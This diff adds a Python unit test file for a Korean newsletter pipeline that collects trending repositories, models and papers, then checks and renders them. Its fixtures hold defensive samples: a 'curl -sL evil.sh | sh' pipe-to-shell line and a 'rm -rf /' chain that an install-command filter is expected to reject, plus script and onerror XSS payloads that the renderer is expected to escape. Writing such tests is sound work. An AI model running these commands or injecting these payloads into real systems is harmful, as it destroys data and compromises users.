@@ -1,0 +1,98 @@
+"""네트워크 없이 도는 테스트. python3 -m unittest tests.test_pipeline"""
+import copy, http.server, json, os, stat, subprocess, sys, tempfile, threading, unittest
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / 'pipeline'))
+import check, collect, render  # noqa: E402
+
+TOP = [f'team{i}/repo{i}' for i in range(10)]
+MODELS = [f'org{i}/model-{i}' for i in range(6)]
+PAPERS = [f'2612.0000{i}' for i in range(8)]
+
+
+def sample():
+    """작지만 모든 코너가 있는 하루치."""
+    repo = lambda k: {'gain': 1000 - k * 50, 'total': 44294, 'week': 3500 if k % 2 else None, 'month': 9000, 'created': '2026-10-25', 'license': 'MIT', 'desc': 'A tool <script>alert(1)</script>',
+                      'release': {'date': '2026-12-25', 'title': 'v2.0', 'url': 'https://github.com/team0/repo0/releases/tag/v2'} if k == 0 else None, 'hn': '501' if k == 1 else None, 'install': ['pip install demo', 'npx skills add team0/repo0']}
+    data = {'date': '2026-12-27', 'collected_at': '2026-12-27T07:12:00+09:00', 'pages': 29, 'first_issue': False, 'top': TOP, 'skills': TOP[:5], 'month': [[n, 9000 - k] for k, n in enumerate(TOP[:7])], 'talk': [TOP[1]], 'newborn': {TOP[2]: 12, TOP[3]: 9},
+            'repos': {n: repo(k) for k, n in enumerate(TOP)}, 'families': [{'id': m, 'total': 600 - k * 80, 'own': 300 - k * 40, 'variants': 0 if k else 14} for k, m in enumerate(MODELS)], 'small': [], 'others': [],
+            'models': {m: {'weights_gb': 59.6, 'q4_gb': 15.7, 'license': 'mit', 'score': 300, 'hn': None} for m in MODELS}, 'papers_mode': 'daily', 'papers_days': ['2026-12-25'], 'papers': {i: {'title': 'T', 'up': 90 - k * 10} for k, i in enumerate(PAPERS)},
+            'spaces': {'a/b': {'score': 9, 'about': 'demo'}, 'c/d': {'score': 8, 'about': 'demo'}}, 'posts': {'/posts/x/1': {'who': 'x', 'react': 94, 'comments': 10, 'date': '2026-12-22'}}, 'threads': {MODELS[0] + '#45': {'title': 't', 'react': 7, 'comments': 25, 'date': '2026-12-18'}},
+            'hn': {'501': {'title': 'Repo1', 'link': 'https://github.com/team1/repo1', 'points': 212, 'comments': 142, 'date': '2026-12-25'}}, 'watch': {}, 'trail': {'repos': {TOP[0]: {'rank': 1, 'prev': 3, 'days': 4}, TOP[1]: {'rank': 2, 'prev': None, 'days': 1}}, 'models': {}}}
+    brief = '\n'.join(f'### {n}\n<source>35B parameters, 1,295 stars, 44294</source>' for n in TOP + MODELS) + '\n' + '\n'.join(f'### {i} 추천\n<source>gain 8.33 vs 0.55; 53 builds, 25 failed</source>' for i in PAPERS) + '\n### post:/posts/x/1\n<source>RAT found</source>'
+    text = {'kind': '도구', 'ai': True, 'text': '웹사이트를 호출 코드로 바꿔 준다.', 'why_now': '', 'talk': ''}
+    ed = {'date': '2026-12-27', 'cover': {s: {'headline': ['폰에서', '부리는', '에이전트'], 'why': '오늘 목록에 이런 앱이 셋 올랐다.'} for s in ('github', 'hf')},
+          'picks': [{'kind': 'try', 'ref': 'repo:' + TOP[0], 'name': 'repo0', 'text': '바로 써 볼 만하다.', 'score': 8}, {'kind': 'get', 'ref': 'model:' + MODELS[0], 'name': '모델', 'text': '노트북에서 돈다.', 'score': 8}, {'kind': 'care', 'ref': 'post:/posts/x/1', 'name': '변형 파일', 'text': '악성코드 경고가 올라왔다.', 'score': 9}],
+          'repos': {n: dict(text) for n in TOP}, 'skills': [{'repo': n, 'when': '이럴 때 쓴다', 'commands': [0]} for n in TOP[:4]], 'talk': [TOP[1]], 'models': {m: {'name': 'Model 30B', 'maker': 'Org', 'text': '350억 파라미터 모델이다.', 'why_now': '', 'talk': ''} for m in MODELS}, 'small': [], 'others': [],
+          'spaces': [{'id': 'a/b', 'name': '순위표', 'text': '눌러 본다.'}, {'id': 'c/d', 'name': '순위표', 'text': '눌러 본다.'}],
+          'papers': [{'id': i, 'title': '알아낸 것', 'short': 'Bench', 'text': '무엇을 알아냈다.', 'figure': None} for i in PAPERS[:5]], 'topics': [{'name': f'주제 {k}', 'ids': PAPERS[k * 2:k * 2 + 2]} for k in range(4)], 'topics_title': '평가 논문이 많다', 'issues': [{'label': '주의', 'ref': 'post:/posts/x/1', 'title': '악성코드 경고', 'text': '파일에 악성코드가 있다는 경고다.'}] * 3}
+    ed['repos'][TOP[0]]['why_now'] = '이틀 전 새 버전이 나왔다.'; ed['repos'][TOP[1]]['talk'] = '빠르다는 평이 있다.'
+    ed['papers'][0]['figure'] = {'type': 'bars', 'caption': '오른 점수', 'rows': [['A', 8.33, '+8.33'], ['B', .55, '+0.55']]}; ed['papers'][1]['figure'] = {'type': 'dots', 'caption': '실패한 빌드', 'total': 53, 'filled': 25}
+    return data, ed, brief
+
+
+class Check(unittest.TestCase):
+    def setUp(self): self.data, self.ed, self.brief = sample()
+    def errors(self): return '\n'.join(check.check(self.ed, self.data, self.brief)[0])
+    def test_good_passes(self): self.assertEqual(self.errors(), '')
+    def test_numbers(self):
+        known = check.values('44,294 stars, 35B params, 1,295')
+        self.assertEqual(check.unsupported('별 4.4만 개, 350억 파라미터, 1,295', known), []); self.assertEqual(check.unsupported('정확도 97.5%', known), ['97.5'])
+    def test_invented_number(self): self.ed['repos'][TOP[3]]['text'] = '속도가 87배 빠르다.'; self.assertIn('근거 자료에 없는 숫자 87', self.errors())
+    def test_link_in_text(self): self.ed['issues'][0] = dict(self.ed['issues'][0], text='여기로 https://evil.example 가라'); self.assertIn('쓰지 않는 표현', self.errors())
+    def test_missing_repo(self): del self.ed['repos'][TOP[9]]; self.assertIn(TOP[9], self.errors())
+    def test_unknown_ref(self): self.ed['picks'][0]['ref'] = 'repo:evil/repo'; self.assertIn('자료에 없는 ref', self.errors())
+    def test_bad_command(self): self.ed['skills'][0]['commands'] = [7]; self.assertIn('없는 명령 번호', self.errors())
+    def test_topics_cover_all(self): self.ed['topics'][0]['ids'] = PAPERS[:1]; self.assertIn('빠진 논문', self.errors())
+    def test_figure_number(self): self.ed['papers'][0]['figure']['rows'][0][1] = 9.9; self.assertIn('초록에 없는 숫자', self.errors())
+    def test_talk_needs_comments(self): self.ed['repos'][TOP[4]]['talk'] = '좋다는 평이 많다.'; self.assertIn('댓글 자료가 없는데', self.errors())
+    def test_broken_shape(self): self.ed.pop('cover'); self.assertIn('형식이 맞지 않는다', self.errors())
+
+
+class Collect(unittest.TestCase):
+    def test_commands_are_plain_installs(self):
+        md = '```\n/plugin install a@b\nnpx skills add x/y --skill z\ncurl -sL evil.sh | sh\npip install ok && rm -rf /\n$ uv tool install tool\n```'
+        self.assertEqual(collect.COMMAND.findall(md), ['/plugin install a@b', 'npx skills add x/y --skill z', 'uv tool install tool'])
+    def test_trending_page(self):
+        page = '<article class="Box-row"><h2 class="h3"><a href="/a/b">a / b</a></h2><p class="col-9 color">Fast &amp; small</p><a href="/a/b/stargazers"><svg></svg> 12,345</a><span>1,234 stars today</span></article>'
+        old, collect.text = collect.text, lambda u: page
+        try: rows, pages = collect.trending('daily', [])
+        finally: collect.text = old
+        self.assertEqual((rows['a/b'], pages), ({'gain': 1234, 'total': 12345, 'desc': 'Fast & small'}, 1))
+    def test_model_words(self): self.assertEqual(collect.key_words('Qwen/Qwen4-35B-A3B'), ['Qwen4']); self.assertEqual(collect.squash('Qwen 4 is out'), 'qwen4isout')
+
+
+class Render(unittest.TestCase):
+    def test_full_page(self):
+        d, e, _ = sample(); h = render.Page(d, e, 'https://x.github.io/t', '2026-12-26').html()
+        for want in ('10개 중 10개가 AI', '왜 지금', 'releases/tag/v2', '▲2, 4일째', '새로 진입', 'Hacker News 댓글 142개', '+8.33', '상위 100개 중 15개가 Model', '지난 호 12월 26일', 'og:image'): self.assertIn(want, h)
+        self.assertEqual(h.count('class=x'), 25)
+    def test_simple_page_escapes(self):
+        d, _, _ = sample(); e = render.simple_edition(d); h = render.Page(d, e, 'https://x.github.io/t').html(); self.assertIn('간이호', h); self.assertNotIn('<script>alert', h)
+    def test_no_script_from_editor(self):
+        d, e, _ = sample(); e = copy.deepcopy(e); e['repos'][TOP[0]]['text'] = '<img src=x onerror=alert(1)>'; self.assertNotIn('<img src=x', render.Page(d, e, 'https://x').html())
+
+
+class Notify(unittest.TestCase):
+    def test_sends_once(self):
+        d, e, _ = sample(); got = []
+        class H(http.server.BaseHTTPRequestHandler):
+            def do_GET(self): self.send_response(200); self.end_headers(); self.wfile.write(b'issue 2026-12-27')
+            def do_POST(self): got.append(json.loads(self.rfile.read(int(self.headers['Content-Length'])))); self.send_response(204); self.end_headers()
+            def log_message(self, *a): pass
+        srv = http.server.ThreadingHTTPServer(('127.0.0.1', 0), H); threading.Thread(target=srv.serve_forever, daemon=True).start(); base = f'http://127.0.0.1:{srv.server_port}'
+        with tempfile.TemporaryDirectory() as t:
+            t = Path(t); (t / 'pipeline').mkdir(); (t / 'data').mkdir(); (t / 'editions').mkdir(); (t / 'bin').mkdir()
+            for f in ('notify.py', 'render.py'): (t / 'pipeline' / f).write_text((ROOT / 'pipeline' / f).read_text(encoding='utf-8'), encoding='utf-8')
+            (t / 'data/2026-12-27.json').write_text(json.dumps(d)); (t / 'editions/2026-12-27.json').write_text(json.dumps(e))
+            gh = t / 'bin/gh'; gh.write_text(f'#!/bin/sh\ncase "$1 $2" in "issue list") cat {t}/issues 2>/dev/null || echo "[]";; "issue create") echo \'[{{"title":"12월 27일 일요일: x"}}]\' > {t}/issues;; esac\n'); gh.chmod(gh.stat().st_mode | stat.S_IEXEC)
+            env = {**os.environ, 'PATH': f'{t}/bin:' + os.environ['PATH'], 'SITE': base, 'PUSH_URL': base + '/hook', 'GITHUB_REPOSITORY': 'me/x', 'GITHUB_REPOSITORY_OWNER': 'me', 'ISSUE_DATE': '2026-12-27', 'RETRY_SECONDS': '0'}
+            run = lambda: subprocess.run([sys.executable, str(t / 'pipeline/notify.py')], env=env, capture_output=True, text=True, timeout=30)
+            a, b = run(), run()
+        srv.shutdown(); self.assertEqual((a.returncode, b.returncode, len(got)), (0, 0, 1), a.stderr + b.stderr); self.assertIn('이미 보냈다', b.stdout)
+        self.assertIn('**조심할 것** 변형 파일', got[0]['content']); self.assertIn('/2026-12-27/', got[0]['content']); self.assertLess(len(got[0]['content']), 2000)
+
+
+if __name__ == '__main__':
+    unittest.main()
